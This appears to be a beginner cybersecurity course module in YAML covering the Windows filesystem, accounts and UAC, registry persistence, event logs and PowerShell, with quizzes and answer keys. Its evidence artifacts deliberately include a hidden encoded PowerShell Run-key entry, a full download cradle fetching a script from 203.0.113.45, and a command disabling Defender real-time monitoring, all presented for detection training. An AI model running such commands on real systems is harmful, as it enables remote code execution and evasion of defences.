@@ -1,0 +1,443 @@
+id: windows
+title: Windows Fundamentals
+order: 4
+level: beginner
+category: Systems
+summary: The Windows concepts defenders need daily - filesystem layout, accounts and UAC, the registry, event logs and PowerShell - taught with real-world style artifacts.
+objectives:
+  - Navigate the Windows directory structure and know where evidence lives
+  - Explain local accounts, Administrators, UAC and the SYSTEM account
+  - Read registry keys commonly abused for persistence
+  - Interpret key Windows Security event IDs
+  - Read and reason about PowerShell commands
+quests:
+  - id: windows-filesystem
+    title: The Windows Filesystem
+    summary: Learn the directory layout of a Windows system and where users, programs and evidence live.
+    difficulty: beginner
+    type: lesson
+    minutes: 12
+    xp: 50
+    tags: [windows, filesystem]
+    objectives:
+      - Recognise key Windows directories and environment variables
+      - Know where user profiles, temp files and program files live
+      - Understand NTFS permissions and alternate data streams at a high level
+    lesson: |
+      ## Drive letters and key folders
+      Windows uses drive letters; the system drive is usually `C:`.
+
+      | Path | Purpose |
+      |---|---|
+      | `C:\Windows` | the operating system (`%SystemRoot%`) |
+      | `C:\Windows\System32` | core binaries such as cmd.exe, powershell.exe, drivers |
+      | `C:\Program Files` / `C:\Program Files (x86)` | installed 64-bit / 32-bit programs |
+      | `C:\Users\<name>` | user profile (`%USERPROFILE%`) |
+      | `C:\Users\<name>\AppData\Roaming` / `Local` | per-user app data (`%APPDATA%`, `%LOCALAPPDATA%`) |
+      | `C:\ProgramData` | machine-wide app data (hidden) |
+      | `C:\Windows\Temp`, `%TEMP%` | temporary files |
+
+      ## Why defenders care
+      Malware likes **user-writable** locations: `%APPDATA%`, `%TEMP%`, `C:\Users\Public` and `C:\ProgramData`. A `svchost.exe` running from `C:\Users\Public` is suspicious - the genuine one lives in `C:\Windows\System32`.
+
+      ## NTFS
+      NTFS supports per-file permissions (ACLs), encryption, compression and **alternate data streams (ADS)**: hidden extra data attached to a file (`report.txt:hidden.exe`). ADS also store the *Zone.Identifier* "Mark of the Web" that tells Windows a file came from the internet.
+    example: |
+      An EDR alert shows `C:\Users\Public\Libraries\svchost.exe` making network connections. Comparing with the expected path `C:\Windows\System32\svchost.exe` immediately marks it as a masquerading binary (MITRE T1036 Masquerading).
+    questions:
+      - id: q1
+        type: mcq
+        prompt: 'Which environment variable usually points to `C:\Users\<name>\AppData\Roaming`?'
+        options: ['%SYSTEMROOT%', '%APPDATA%', '%PROGRAMFILES%', '%WINDIR%']
+        answer: 1
+        hints: ["Roaming application data."]
+        explanation: '`%APPDATA%` expands to the Roaming profile folder, a common malware persistence location.'
+      - id: q2
+        type: mcq
+        prompt: 'Where does the legitimate `svchost.exe` live?'
+        options: ['C:\Users\Public', 'C:\Windows\System32', 'C:\ProgramData', 'C:\Windows\Temp']
+        answer: 1
+        hints: ["Core OS binaries live under the Windows folder."]
+        explanation: 'The genuine svchost.exe is in `C:\Windows\System32`. Copies elsewhere are a red flag.'
+      - id: q3
+        type: fill
+        prompt: "The NTFS feature that can hide data inside an extra named stream of a file is called an alternate data ____"
+        answer: [stream]
+        hints: ["Abbreviated ADS."]
+        explanation: "**Alternate data streams** - also used legitimately for the Zone.Identifier (Mark of the Web)."
+      - id: q4
+        type: multi
+        prompt: "Which locations are writable by normal users and therefore favoured by malware? Select all that apply."
+        options: ['%TEMP%', '%APPDATA%', 'C:\Windows\System32', 'C:\Users\Public']
+        answer: [0, 1, 3]
+        hints: ["System32 requires administrator rights to modify."]
+        explanation: 'Temp, AppData and Users\Public are user-writable; System32 is protected.'
+      - id: q5
+        type: truefalse
+        prompt: '32-bit programs on 64-bit Windows are normally installed in `C:\Program Files (x86)`.'
+        answer: true
+        hints: ["The (x86) folder exists for a reason."]
+        explanation: 'True - 64-bit programs use `C:\Program Files`.'
+    related: [windows-users-uac, windows-registry]
+    references:
+      - { title: "Microsoft - File path formats on Windows", url: "https://learn.microsoft.com/en-us/dotnet/standard/io/file-path-formats" }
+
+  - id: windows-users-uac
+    title: Accounts, Administrators and UAC
+    summary: Understand Windows account types, privilege levels and why UAC exists.
+    difficulty: beginner
+    type: lesson
+    minutes: 15
+    xp: 50
+    tags: [windows, accounts, privilege]
+    prerequisites: [windows-filesystem]
+    objectives:
+      - Distinguish standard users, administrators and SYSTEM
+      - Explain what User Account Control does and does not protect
+      - Recognise local versus domain accounts and well-known SIDs
+    lesson: |
+      ## Account types
+      - **Standard user** - can run programs and change their own files, not the system.
+      - **Administrator** (member of the local *Administrators* group) - can change the whole machine.
+      - **NT AUTHORITY\SYSTEM** - the built-in account the OS and many services run as; more powerful than an administrator on the local machine.
+      - **Domain accounts** - defined in Active Directory (`CORP\alice`) and usable on many machines; **local accounts** exist only on one machine.
+
+      Every account and group has a **SID** (security identifier). Well-known ones: `S-1-5-18` is SYSTEM, and SIDs ending in **-500** are the built-in Administrator account.
+
+      ## User Account Control (UAC)
+      Since Windows Vista, administrators run with a **filtered token** by default. When a program needs admin rights, UAC shows a consent prompt and starts it with the full token ("elevated").
+      - UAC reduces accidental damage and drive-by elevation.
+      - Microsoft does **not** treat UAC as a security boundary; many UAC bypass techniques exist (MITRE T1548.002). Real protection is not giving users admin rights at all.
+
+      ## Least privilege
+      Daily work should use a standard account; administration should use a separate admin account, ideally from a privileged access workstation.
+    example: |
+      Helpdesk finds that 60% of staff are local administrators "so they can install printers". An attacker who phishes any of them gets admin rights immediately and can disable antivirus. The fix: remove local admin rights, deploy printers centrally, and use a just-in-time elevation tool for exceptions.
+    questions:
+      - id: q1
+        type: mcq
+        prompt: Which built-in account has the highest privileges on a local Windows machine?
+        options: [Guest, A standard user, NT AUTHORITY\SYSTEM, DefaultAccount]
+        answer: 2
+        hints: ["Services and the OS itself run as this account."]
+        explanation: "**SYSTEM** is the most privileged local account; it is what attackers aim for with privilege escalation."
+      - id: q2
+        type: truefalse
+        prompt: Microsoft considers UAC a security boundary that attackers cannot bypass.
+        answer: false
+        hints: ["Search memory: MITRE T1548.002 is called 'Bypass User Account Control'."]
+        explanation: False. UAC is a convenience and defence-in-depth feature, not a security boundary; bypasses are common.
+      - id: q3
+        type: short
+        prompt: "What is the well-known SID of the local SYSTEM account?"
+        answer: [S-1-5-18]
+        hints: ["It begins with S-1-5- and ends in 18."]
+        explanation: "**S-1-5-18** is LocalSystem."
+      - id: q4
+        type: scenario
+        prompt: "A user needs admin rights only when installing approved software. Name the security principle that says they should otherwise run as a standard user. (two words)"
+        answer: [least privilege, principle of least privilege, least-privilege]
+        hints: ["Give only the minimum rights needed."]
+        explanation: "**Least privilege**: grant the minimum access required, for the minimum time."
+      - id: q5
+        type: mcq
+        prompt: "The account name `CORP\\alice` most likely refers to..."
+        options: ["A local account on alice's laptop", "A domain account in the CORP Active Directory domain", "The SYSTEM account", "A guest account"]
+        answer: 1
+        hints: ["DOMAIN\\user format."]
+        explanation: "`DOMAIN\\username` denotes a domain account."
+    related: [windows-event-logs, authz-models]
+    references:
+      - { title: "Microsoft - How User Account Control works", url: "https://learn.microsoft.com/en-us/windows/security/application-security/application-control/user-account-control/how-it-works" }
+
+  - id: windows-registry
+    title: The Registry and Persistence
+    summary: Read registry exports and find the autorun keys attackers use to survive reboots.
+    difficulty: intermediate
+    type: investigation
+    minutes: 20
+    xp: 80
+    tags: [windows, registry, persistence]
+    prerequisites: [windows-users-uac]
+    artifacts:
+      - name: run-keys.reg
+        kind: config
+        content: |
+          Windows Registry Editor Version 5.00
+
+          [HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Run]
+          "SecurityHealth"="C:\\Windows\\System32\\SecurityHealthSystray.exe"
+          "VMwareTools"="\"C:\\Program Files\\VMware\\VMware Tools\\vmtoolsd.exe\" -n vmusr"
+
+          [HKEY_CURRENT_USER\SOFTWARE\Microsoft\Windows\CurrentVersion\Run]
+          "OneDrive"="\"C:\\Users\\jsmith\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe\" /background"
+          "WindowsUpdateHelper"="powershell.exe -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA"
+
+          [HKEY_CURRENT_USER\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce]
+          "Cleanup"="C:\\Users\\jsmith\\AppData\\Roaming\\tmp\\c.bat"
+    objectives:
+      - Name the five registry root keys
+      - Locate Run and RunOnce autostart keys
+      - Spot a malicious autorun entry in a registry export
+    lesson: |
+      ## Structure
+      The registry is a hierarchical database of configuration. Root keys (hives):
+      | Root | Contents |
+      |---|---|
+      | `HKEY_LOCAL_MACHINE` (HKLM) | machine-wide settings |
+      | `HKEY_CURRENT_USER` (HKCU) | settings for the logged-on user |
+      | `HKEY_USERS` (HKU) | all loaded user profiles |
+      | `HKEY_CLASSES_ROOT` (HKCR) | file associations, COM |
+      | `HKEY_CURRENT_CONFIG` (HKCC) | current hardware profile |
+
+      Keys contain **values** with a name, a type (REG_SZ string, REG_DWORD number, ...) and data.
+
+      ## Autostart (persistence) locations
+      Programs listed here start automatically at logon:
+      - `HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run` (all users, needs admin to write)
+      - `HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run` (current user, **no admin needed**)
+      - `...\RunOnce` - runs once at next logon, then the value is deleted
+
+      This is MITRE ATT&CK **T1547.001 - Registry Run Keys / Startup Folder**.
+
+      ## Red flags in an autorun value
+      - `powershell.exe` with `-w hidden` and `-enc` (an encoded command)
+      - executables in `AppData`, `Temp` or `Users\Public`
+      - names that imitate Windows components ("WindowsUpdateHelper")
+
+      Open the **Evidence** tab and review `run-keys.reg`.
+    example: |
+      `-enc` passes a base64-encoded UTF-16LE command to PowerShell. Decoding the value in this export reveals the beginning of a download cradle `IEX (New-Object Net.WebClient)` - code that downloads and executes a script in memory.
+    questions:
+      - id: q1
+        type: file
+        prompt: "Which value name in `run-keys.reg` is the malicious persistence entry that launches hidden PowerShell?"
+        answer: [WindowsUpdateHelper]
+        hints: ["Look for -w hidden and -enc."]
+        explanation: "**WindowsUpdateHelper** runs `powershell.exe -w hidden -enc ...` - a hidden window and an encoded command disguised with a Windows-sounding name."
+      - id: q2
+        type: mcq
+        prompt: "Why could the attacker write that value without administrator rights?"
+        options: ["It is under HKCU, which the user can modify", "Run keys never require admin", "PowerShell elevates automatically", "The .reg file was signed"]
+        answer: 0
+        hints: ["Which hive is it under?"]
+        explanation: "HKCU belongs to the current user, so any process running as that user can add a Run value."
+      - id: q3
+        type: short
+        prompt: "Which PowerShell parameter in the entry indicates a **base64-encoded command**? (include the dash)"
+        answer: ["-enc", "-encodedcommand", "-e"]
+        hints: ["It is short for -EncodedCommand."]
+        explanation: "`-enc` (EncodedCommand) accepts base64 UTF-16LE text - often used to obfuscate."
+      - id: q4
+        type: fill
+        prompt: "Values under the ____ key run only once at the next logon and are then removed."
+        answer: [RunOnce, run once]
+        hints: ["Look at the third section of the export."]
+        explanation: "**RunOnce** - here it launches a batch file from AppData, also suspicious."
+      - id: q5
+        type: short
+        prompt: "What is the MITRE ATT&CK sub-technique ID for Registry Run Keys / Startup Folder?"
+        answer: [T1547.001]
+        hints: ["Mentioned in the lesson. Format T####.###"]
+        explanation: "**T1547.001** (Boot or Logon Autostart Execution: Registry Run Keys / Startup Folder)."
+    related: [windows-event-logs, triage-compromised-host]
+    references:
+      - { title: "MITRE ATT&CK T1547.001", url: "https://attack.mitre.org/techniques/T1547/001/" }
+
+  - id: windows-event-logs
+    title: Windows Event Logs
+    summary: Learn the Security event IDs every analyst should know and investigate a password-spraying attempt.
+    difficulty: intermediate
+    type: investigation
+    minutes: 25
+    xp: 90
+    tags: [windows, event-logs, detection]
+    prerequisites: [windows-users-uac]
+    artifacts:
+      - name: security-events.csv
+        kind: log
+        content: |
+          TimeCreated,EventID,Account,LogonType,SourceIp,Status,Details
+          2026-03-14T06:10:02Z,4624,CORP\svc_backup,5,-,,Service logon
+          2026-03-14T06:31:44Z,4625,CORP\a.lee,3,198.51.100.14,0xC000006A,Bad password
+          2026-03-14T06:31:45Z,4625,CORP\m.khan,3,198.51.100.14,0xC000006A,Bad password
+          2026-03-14T06:31:45Z,4625,CORP\j.smith,3,198.51.100.14,0xC000006A,Bad password
+          2026-03-14T06:31:46Z,4625,CORP\p.ortiz,3,198.51.100.14,0xC000006A,Bad password
+          2026-03-14T06:31:46Z,4625,CORP\t.nguyen,3,198.51.100.14,0xC000006A,Bad password
+          2026-03-14T06:31:47Z,4625,CORP\r.brown,3,198.51.100.14,0xC0000064,User does not exist
+          2026-03-14T06:31:48Z,4624,CORP\j.smith,3,198.51.100.14,,Successful network logon
+          2026-03-14T06:33:10Z,4672,CORP\j.smith,-,-,,Special privileges assigned to new logon
+          2026-03-14T06:35:59Z,4720,CORP\helpdesk2,-,-,,A user account was created (by CORP\j.smith)
+          2026-03-14T06:36:20Z,4732,CORP\helpdesk2,-,-,,Member added to Administrators (by CORP\j.smith)
+          2026-03-14T06:50:00Z,1102,CORP\j.smith,-,-,,The audit log was cleared
+    objectives:
+      - Recall the meaning of 4624, 4625, 4672, 4720, 4732 and 1102
+      - Recognise password spraying versus brute force
+      - Build an attack timeline from event logs
+    lesson: |
+      ## Where the logs are
+      Event Viewer shows logs stored as `.evtx` files in `C:\Windows\System32\winevt\Logs`. The most important for security is the **Security** log; others include System, Application, PowerShell/Operational and Sysmon (if installed).
+
+      ## Event IDs to memorise
+      | ID | Meaning |
+      |---|---|
+      | **4624** | successful logon |
+      | **4625** | failed logon |
+      | **4634 / 4647** | logoff |
+      | **4648** | logon with explicit credentials (runas) |
+      | **4672** | special (admin) privileges assigned to a logon |
+      | **4688** | new process created |
+      | **4720** | user account created |
+      | **4732** | member added to a security-enabled local group |
+      | **4740** | account locked out |
+      | **1102** | the Security audit log was cleared |
+
+      ## Logon types
+      2 = interactive (keyboard), 3 = network (SMB, etc.), 4 = batch, 5 = service, **10 = RemoteInteractive (RDP)**.
+
+      ## Spraying vs brute force
+      - **Brute force**: many passwords against **one** account.
+      - **Password spraying**: one (or few) common passwords against **many** accounts, staying under lockout thresholds.
+
+      Failure status codes help: `0xC000006A` = wrong password, `0xC0000064` = user does not exist.
+    example: |
+      Many 4625 events from one IP, each for a different user, one second apart, followed by a 4624 for one of them, is the textbook signature of a successful password spray. What happens next (new accounts, group changes, log clearing) shows the attacker's intent.
+    questions:
+      - id: q1
+        type: log
+        prompt: "Which account did the attacker successfully log on as?"
+        answer: ['CORP\j.smith', j.smith]
+        hints: ["Find the 4624 from the attacking IP."]
+        explanation: '**CORP\j.smith** - the spray succeeded at 06:31:48.'
+      - id: q2
+        type: mcq
+        prompt: "What type of attack produced the 4625 burst?"
+        options: ["Brute force against one account", "Password spraying across many accounts", "Pass-the-hash", "Kerberoasting"]
+        answer: 1
+        hints: ["Count how many different accounts were targeted."]
+        explanation: "One source, many accounts, one attempt each: **password spraying**."
+      - id: q3
+        type: short
+        prompt: "What is the name of the account the attacker created?"
+        answer: ['CORP\helpdesk2', helpdesk2]
+        hints: ["Event 4720."]
+        explanation: '**helpdesk2** was created and then added to Administrators (4732) - persistence through a backdoor account.'
+      - id: q4
+        type: short
+        prompt: "Which event ID shows the attacker tried to cover their tracks?"
+        answer: ["1102"]
+        hints: ["The last event in the file."]
+        explanation: "**1102** - the Security log was cleared. Logs forwarded to a SIEM survive this, which is why central collection matters."
+      - id: q5
+        type: mcq
+        prompt: "Logon type 10 indicates..."
+        options: ["A service logon", "A network logon to a file share", "A Remote Desktop (RDP) logon", "A scheduled task"]
+        answer: 2
+        hints: ["RemoteInteractive."]
+        explanation: "Type **10** is RemoteInteractive, i.e. RDP."
+      - id: q6
+        type: order
+        prompt: "Put the attacker's actions in chronological order:"
+        items: ["Password spray (4625 burst)", "Successful logon as j.smith (4624)", "Admin privileges assigned (4672)", "Backdoor account created (4720)", "Backdoor added to Administrators (4732)", "Security log cleared (1102)"]
+        hints: ["Use the timestamps in the CSV."]
+        explanation: "The timeline reads straight from the timestamps: spray, logon, privileges, account creation, group change, log clearing."
+    related: [windows-registry, alert-triage]
+    references:
+      - { title: "Microsoft - Events to monitor", url: "https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/plan/appendix-l--events-to-monitor" }
+
+  - id: windows-powershell-basics
+    title: Reading PowerShell Like an Analyst
+    summary: Understand PowerShell's object pipeline and decode the suspicious command lines you will meet in alerts.
+    difficulty: intermediate
+    type: lesson
+    minutes: 20
+    xp: 80
+    tags: [windows, powershell, scripting]
+    prerequisites: [windows-filesystem]
+    artifacts:
+      - name: alert-commandlines.txt
+        kind: code
+        language: powershell
+        content: |
+          # 1 - inventory
+          Get-Process | Where-Object { $_.CPU -gt 100 } | Sort-Object CPU -Descending | Select-Object -First 5 Name, Id, CPU
+
+          # 2 - from EDR alert
+          powershell.exe -NoP -NonI -W Hidden -Exec Bypass -Command "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.45/a.ps1')"
+
+          # 3 - admin task
+          Get-LocalGroupMember -Group Administrators
+
+          # 4 - from EDR alert
+          Set-MpPreference -DisableRealtimeMonitoring $true
+    objectives:
+      - Read Verb-Noun cmdlets and the object pipeline
+      - Recognise download cradles and defence-evasion commands
+      - Explain why execution policy is not a security control
+    lesson: |
+      ## Cmdlets and objects
+      PowerShell commands (cmdlets) follow **Verb-Noun** naming: `Get-Process`, `Stop-Service`, `Get-ChildItem`. Unlike Unix shells, the pipeline passes **objects**, not text:
+      ```powershell
+      Get-Service | Where-Object Status -eq 'Running' | Select-Object Name
+      ```
+      Useful aliases: `ls`/`dir` = Get-ChildItem, `cat` = Get-Content, `ps` = Get-Process.
+
+      ## Red flags in command lines
+      | Fragment | Meaning |
+      |---|---|
+      | `-NoP` | no profile |
+      | `-NonI` | non-interactive |
+      | `-W Hidden` | hide the window |
+      | `-Exec Bypass` / `-ep bypass` | ignore execution policy |
+      | `-enc` / `-EncodedCommand` | base64-encoded command |
+      | `IEX` / `Invoke-Expression` | execute a string as code |
+      | `DownloadString`, `Invoke-WebRequest`, `iwr` | fetch content from the web |
+
+      `IEX (New-Object Net.WebClient).DownloadString('http://...')` is a **download cradle**: it fetches a script and runs it in memory without touching disk.
+
+      ## Execution policy is not a security boundary
+      Execution policy only prevents *accidental* script execution and is trivially bypassed (`-ExecutionPolicy Bypass`). Real controls: **Constrained Language Mode** with application control (WDAC/AppLocker), **Script Block Logging** (event 4104), AMSI, and EDR.
+    example: |
+      Command 4 in the evidence file disables Microsoft Defender real-time monitoring (MITRE T1562.001 Impair Defenses). Seen right after a download cradle, it strongly suggests an attacker preparing to run tooling that Defender would otherwise catch.
+    questions:
+      - id: q1
+        type: mcq
+        prompt: "In PowerShell, what flows through the pipeline between cmdlets?"
+        options: ["Plain text lines", "Objects with properties", "Binary streams only", "Environment variables"]
+        answer: 1
+        hints: ["That is why `Where-Object CPU -gt 100` works."]
+        explanation: PowerShell passes **objects**, so later cmdlets can filter and sort on properties.
+      - id: q2
+        type: file
+        prompt: "In `alert-commandlines.txt`, from which IP address does command 2 download its script?"
+        answer: [203.0.113.45]
+        hints: ["Look inside DownloadString(...)."]
+        explanation: "The cradle fetches `http://203.0.113.45/a.ps1` and executes it with IEX."
+      - id: q3
+        type: fill
+        prompt: "`IEX` is an alias for the cmdlet Invoke-____"
+        answer: [Expression]
+        hints: ["It evaluates a string as code."]
+        explanation: "IEX = **Invoke-Expression**."
+      - id: q4
+        type: multi
+        prompt: "Which commands in the evidence file should be treated as malicious or suspicious? Select all that apply."
+        options: ["1 - Get-Process inventory", "2 - hidden download cradle", "3 - list Administrators", "4 - disable Defender realtime monitoring"]
+        answer: [1, 3]
+        hints: ["Inventory and group listing are routine admin tasks."]
+        explanation: "Command 2 downloads and runs code in memory; command 4 disables antivirus. 1 and 3 are normal administration (although 3 is also attacker discovery, context matters)."
+      - id: q5
+        type: truefalse
+        prompt: "Setting the execution policy to Restricted prevents an attacker from running PowerShell code."
+        answer: false
+        hints: ["What does `-Exec Bypass` do?"]
+        explanation: "False - execution policy is a safety feature, not a security boundary, and is bypassed with a single flag."
+      - id: q6
+        type: short
+        prompt: "Which Windows event ID records PowerShell Script Block Logging?"
+        answer: ["4104"]
+        hints: ["It is in the 4100 range of the PowerShell/Operational log."]
+        explanation: "Event **4104** captures the deobfuscated script block text - invaluable for investigations."
+    related: [windows-registry, edr-av]
+    references:
+      - { title: "Microsoft - about_Logging_Windows", url: "https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_logging_windows" }
